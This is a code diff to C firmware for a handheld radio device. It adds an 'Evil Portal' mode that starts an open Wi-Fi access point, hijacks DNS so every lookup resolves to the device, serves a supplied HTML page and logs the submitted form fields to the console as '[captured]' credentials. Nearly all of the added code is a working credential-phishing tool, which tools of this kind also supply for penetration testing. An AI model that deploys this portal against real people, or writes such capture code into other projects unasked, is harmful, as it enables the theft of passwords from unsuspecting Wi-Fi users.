@@ -8,6 +8,13 @@
 #include <stdlib.h>
 #include <string.h>
 
+#include <arpa/inet.h>
+#include <errno.h>
+#include <fcntl.h>
+#include <netinet/in.h>
+#include <sys/socket.h>
+#include <unistd.h>
+
 #define TAG "WifiBoard"
 
 #define CP0_WIFI_MAX_AP   48
@@ -590,6 +597,220 @@ static void marauder_worker(void) {
 }
 
 /* ------------------------------------------------------------------ */
+/* Evil Portal: an open Wi-Fi AP + captive portal. The app (original-fw    */
+/* path) sends "setap=<name>\n" and waits for "ap set", then "sethtml=" +   */
+/* the page + "\n"; "reset" stops it. We reply "ap set" at once, then on    */
+/* sethtml bring up an OPEN AP on wlan0 (nmcli, ipv4 shared) with DNS       */
+/* hijacked to us, and serve the page on :80, logging posted form fields    */
+/* back to the app's console. NOTE: the C0 has ONE radio, so the portal     */
+/* takes over Wi-Fi (the home connection drops) until the app exits, which  */
+/* restores it. Captive portals have no uplink by design.                   */
+/* ------------------------------------------------------------------ */
+
+#define CP0_EP_HTML_MAX 16384
+#define EP_CONN         "pocketrf-portal"
+#define EP_GW           "10.42.0.1"
+#define EP_DNS_DIR      "/etc/NetworkManager/dnsmasq-shared.d"
+#define EP_DNS_CONF     EP_DNS_DIR "/pocketrf-portal.conf"
+
+static char ep_html[CP0_EP_HTML_MAX];
+static size_t ep_html_len;
+static char ep_cmdbuf[CP0_EP_HTML_MAX + 64]; /* static: too big for the 8KB worker stack */
+static char ep_ssid[64];
+static int ep_listen = -1;
+static bool ep_portal_up;
+
+static void ep_print(const char* s) {
+    furi_stream_buffer_send(B.rsp, s, strlen(s), 0);
+}
+
+static void ep_ap_up(void) {
+    /* Captive DNS: NetworkManager's shared mode runs dnsmasq and reads this
+     * drop-in, so every lookup resolves to us and phones pop the portal. */
+    cp0_wifi_proc_run((const char* const[]){"mkdir", "-p", EP_DNS_DIR, NULL}, 3000);
+    int fd = open(EP_DNS_CONF, O_WRONLY | O_CREAT | O_TRUNC, 0644);
+    if(fd >= 0) {
+        const char* c = "address=/#/" EP_GW "\n";
+        if(write(fd, c, strlen(c)) < 0) FURI_LOG_W(TAG, "dns conf write failed");
+        close(fd);
+    }
+    /* Open AP (no security) sharing mode; replaces any stale profile. Taking
+     * the radio to AP mode drops the station (home Wi-Fi) connection. */
+    cp0_wifi_proc_run((const char* const[]){"nmcli", "connection", "delete", EP_CONN, NULL}, 5000);
+    cp0_wifi_proc_run(
+        (const char* const[]){"nmcli", "connection", "add",   "type",      "wifi",
+                              "ifname", B.ifname,     "con-name", EP_CONN,  "autoconnect",
+                              "no",     "ssid",       ep_ssid, "mode",      "ap",
+                              "ipv4.method", "shared", NULL},
+        8000);
+    cp0_wifi_proc_run((const char* const[]){"nmcli", "connection", "up", EP_CONN, NULL}, 20000);
+}
+
+static void ep_ap_down(void) {
+    cp0_wifi_proc_run((const char* const[]){"nmcli", "connection", "down", EP_CONN, NULL}, 8000);
+    cp0_wifi_proc_run((const char* const[]){"nmcli", "connection", "delete", EP_CONN, NULL}, 5000);
+    unlink(EP_DNS_CONF);
+    /* Hand the radio back to the station so the C0 rejoins home Wi-Fi. */
+    cp0_wifi_proc_run((const char* const[]){"nmcli", "device", "connect", B.ifname, NULL}, 15000);
+}
+
+static void ep_http_open(void) {
+    ep_listen = socket(AF_INET, SOCK_STREAM, 0);
+    if(ep_listen < 0) return;
+    int one = 1;
+    setsockopt(ep_listen, SOL_SOCKET, SO_REUSEADDR, &one, sizeof(one));
+    struct sockaddr_in addr;
+    memset(&addr, 0, sizeof(addr));
+    addr.sin_family = AF_INET;
+    addr.sin_port = htons(80);
+    addr.sin_addr.s_addr = htonl(INADDR_ANY);
+    if(bind(ep_listen, (struct sockaddr*)&addr, sizeof(addr)) < 0 || listen(ep_listen, 8) < 0) {
+        FURI_LOG_W(TAG, "portal bind :80 failed (errno %d)", errno);
+        close(ep_listen);
+        ep_listen = -1;
+        return;
+    }
+    fcntl(ep_listen, F_SETFL, O_NONBLOCK);
+}
+
+static void ep_write_all(int fd, const char* p, size_t n) {
+    size_t off = 0;
+    for(int t = 0; off < n && t < 200 && B.running; t++) {
+        ssize_t w = write(fd, p + off, n - off);
+        if(w > 0) {
+            off += (size_t)w;
+            continue;
+        }
+        if(w < 0 && (errno == EAGAIN || errno == EWOULDBLOCK)) {
+            furi_delay_ms(5);
+            continue;
+        }
+        break; /* error or closed */
+    }
+}
+
+/* Accept and serve at most one pending connection; returns quickly. */
+static void ep_http_poll(void) {
+    if(ep_listen < 0) return;
+    int c = accept(ep_listen, NULL, NULL);
+    if(c < 0) return; /* EAGAIN: nothing waiting */
+    fcntl(c, F_SETFL, O_NONBLOCK);
+
+    char req[2048];
+    size_t rn = 0;
+    bool have_headers = false;
+    for(int t = 0; t < 40 && rn < sizeof(req) - 1; t++) {
+        ssize_t r = read(c, req + rn, sizeof(req) - 1 - rn);
+        if(r > 0) {
+            rn += (size_t)r;
+            req[rn] = '\0';
+            if(strstr(req, "\r\n\r\n")) {
+                have_headers = true;
+                /* one more short read for a POST body, then stop */
+            }
+            continue;
+        }
+        if(r == 0) break; /* peer closed */
+        if(errno == EAGAIN || errno == EWOULDBLOCK) {
+            if(have_headers) break; /* headers in; don't wait on keep-alive */
+            furi_delay_ms(10);
+            continue;
+        }
+        break;
+    }
+    req[rn] = '\0';
+
+    /* Log any submitted form fields (the captured credentials) to the console. */
+    if(strncmp(req, "POST", 4) == 0) {
+        char* body = strstr(req, "\r\n\r\n");
+        if(body && body[4]) {
+            char line[300];
+            snprintf(line, sizeof(line), "[captured] %s\n", body + 4);
+            ep_print(line);
+        }
+    }
+
+    char hdr[160];
+    int hl = snprintf(
+        hdr,
+        sizeof(hdr),
+        "HTTP/1.0 200 OK\r\nContent-Type: text/html\r\nContent-Length: %d\r\n"
+        "Connection: close\r\n\r\n",
+        (int)ep_html_len);
+    ep_write_all(c, hdr, (size_t)hl);
+    ep_write_all(c, ep_html, ep_html_len);
+    close(c);
+}
+
+static void ep_handle(char* cmd, size_t len) {
+    if(strncmp(cmd, "setap=", 6) == 0) {
+        strncpy(ep_ssid, cmd + 6, sizeof(ep_ssid) - 1);
+        ep_ssid[sizeof(ep_ssid) - 1] = '\0';
+        /* trim a trailing newline */
+        size_t n = strlen(ep_ssid);
+        while(n && (ep_ssid[n - 1] == '\n' || ep_ssid[n - 1] == '\r')) ep_ssid[--n] = '\0';
+        ep_print("ap set\n"); /* takes the app's original-firmware path */
+    } else if(strncmp(cmd, "sethtml=", 8) == 0) {
+        const char* h = cmd + 8;
+        size_t hl = len - 8;
+        while(hl && (h[hl - 1] == '\n' || h[hl - 1] == '\r')) hl--; /* drop the trailing \n */
+        if(hl > sizeof(ep_html) - 1) hl = sizeof(ep_html) - 1;
+        memcpy(ep_html, h, hl);
+        ep_html[hl] = '\0';
+        ep_html_len = hl;
+        if(!ep_ssid[0]) strcpy(ep_ssid, "PocketRF");
+        ep_print("Starting portal (Wi-Fi switches to AP)...\n");
+        ep_ap_up();
+        ep_http_open();
+        ep_portal_up = (ep_listen >= 0);
+        ep_print(ep_portal_up ? "Portal up. Captures appear below.\n" : "Portal failed (port 80?).\n");
+    } else if(strncmp(cmd, "reset", 5) == 0 || strstr(cmd, "stopscan")) {
+        if(ep_portal_up || ep_listen >= 0) {
+            if(ep_listen >= 0) close(ep_listen);
+            ep_listen = -1;
+            ep_ap_down();
+            ep_portal_up = false;
+            ep_print("Portal stopped; Wi-Fi restored.\n");
+        }
+    } else if(strncmp(cmd, "help", 4) == 0) {
+        ep_print("PocketRF Evil Portal (built-in Wi-Fi).\n");
+    }
+}
+
+static void evilportal_worker(void) {
+    size_t len = 0;
+    int idle = 0;
+    ep_ssid[0] = '\0';
+    ep_html_len = 0;
+    ep_portal_up = false;
+    ep_listen = -1;
+    while(B.running) {
+        uint8_t b;
+        if(furi_stream_buffer_receive(B.cmd, &b, 1, 20) == 1) {
+            if(len < sizeof(ep_cmdbuf) - 1) ep_cmdbuf[len++] = (char)b;
+            idle = 0;
+            continue;
+        }
+        idle += 20;
+        /* A whole command/page arrives as one burst; process it after a short
+         * silence (the app sends setap, waits for "ap set", then sethtml). */
+        if(len > 0 && idle >= 200) {
+            ep_cmdbuf[len] = '\0';
+            ep_handle(ep_cmdbuf, len);
+            len = 0;
+        }
+        if(ep_portal_up) ep_http_poll();
+    }
+    /* teardown on app exit */
+    if(ep_listen >= 0) close(ep_listen);
+    ep_listen = -1;
+    if(ep_portal_up) {
+        ep_ap_down();
+        ep_portal_up = false;
+    }
+}
+
+/* ------------------------------------------------------------------ */
 /* Flipagotchi / Pwnpal: a pwnagotchi face display. A real setup needs an  */
 /* ESP companion running pwnagotchi (monitor mode + handshake capture),    */
 /* which the BCM43439 cannot do. We keep the app alive (so it does not      */
@@ -652,6 +873,9 @@ static int32_t cp0_wifi_worker(void* ctx) {
     case Cp0WifiProtoPwn:
         pwn_worker();
         break;
+    case Cp0WifiProtoEvilPortal:
+        evilportal_worker();
+        break;
     default:
         break;
     }
@@ -680,6 +904,8 @@ void cp0_wifi_board_select_by_app(const char* app_name) {
      * capture. Keep them alive and show a message (see pwn_worker). */
     else if(strcmp(app_name, "Flipagotchi") == 0 || strcmp(app_name, "Pwnpal") == 0)
         B.proto = Cp0WifiProtoPwn;
+    else if(strcmp(app_name, "Evil Portal") == 0)
+        B.proto = Cp0WifiProtoEvilPortal;
 }
 
 bool cp0_wifi_board_active(void) {
